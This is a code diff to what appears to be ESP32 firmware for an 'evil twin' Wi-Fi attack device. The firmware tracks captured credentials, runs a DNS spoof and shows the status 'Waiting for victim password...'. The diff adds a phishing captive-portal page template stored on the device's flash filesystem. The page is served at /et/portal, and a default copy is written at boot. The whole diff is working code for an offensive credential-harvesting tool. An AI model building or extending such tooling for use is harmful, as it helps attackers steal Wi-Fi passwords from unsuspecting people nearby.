@@ -89,6 +89,7 @@ static et_cap_t s_et_caps[ET_MAX_CAPTURED];
 static volatile int s_et_cap_count = 0;
 static char s_et_portal_url[64];
 static char s_et_dns_ip[16];
+static char s_et_template_path[64] = "/littlefs/tpl_generic.html";
 static volatile bool s_et_dns_run = false;
 static wifi_config_t s_et_saved_ap;
 static bool s_et_have_saved = false;
@@ -4725,6 +4726,7 @@ static esp_err_t cyber_et_start_handler(httpd_req_t *req) {
 
     s_et_verify_state = 0;
     s_et_verify_pass[0] = 0;
+    snprintf(s_et_template_path, sizeof(s_et_template_path), "/littlefs/tpl_generic.html");
     snprintf(s_et_verify_msg, sizeof(s_et_verify_msg), "Waiting for victim password...");
     s_et_cap_count = 0;
     s_et_clients = 0;
@@ -4879,6 +4881,14 @@ static esp_err_t et_catchall_get_handler(httpd_req_t *req) {
     }
     if (strncmp(uri, "/et/portal", 10) == 0) {
         httpd_resp_set_type(req, "text/html");
+        FILE *tf = fopen(s_et_template_path, "rb");
+        if (tf) {
+            char tbuf[1024]; size_t n;
+            while ((n = fread(tbuf, 1, sizeof(tbuf), tf)) > 0) httpd_resp_send_chunk(req, tbuf, n);
+            fclose(tf);
+            httpd_resp_send_chunk(req, NULL, 0);
+            return ESP_OK;
+        }
         httpd_resp_send(req, et_html_start, HTTPD_RESP_USE_STRLEN);
         return ESP_OK;
     }
@@ -5752,7 +5762,19 @@ void app_main(void) {
             .dont_mount = false,
         };
         esp_err_t lfs_err = esp_vfs_littlefs_register(&lfs_conf);
-        if (lfs_err == ESP_OK) ESP_LOGI(TAG, "LittleFS mounted at /littlefs");
+        if (lfs_err == ESP_OK) {
+            ESP_LOGI(TAG, "LittleFS mounted at /littlefs");
+            if (access("/littlefs/tpl_generic.html", F_OK) != 0) {
+                FILE *tf = fopen("/littlefs/tpl_generic.html", "wb");
+                if (tf) {
+                    fwrite(et_html_start, 1, strlen(et_html_start), tf);
+                    fclose(tf);
+                    ESP_LOGI(TAG, "Default tpl_generic.html written to LittleFS");
+                } else {
+                    ESP_LOGW(TAG, "Could not write tpl_generic.html to LittleFS");
+                }
+            }
+        }
         else ESP_LOGW(TAG, "LittleFS mount failed: %s", esp_err_to_name(lfs_err));
     }
     wifi_init();
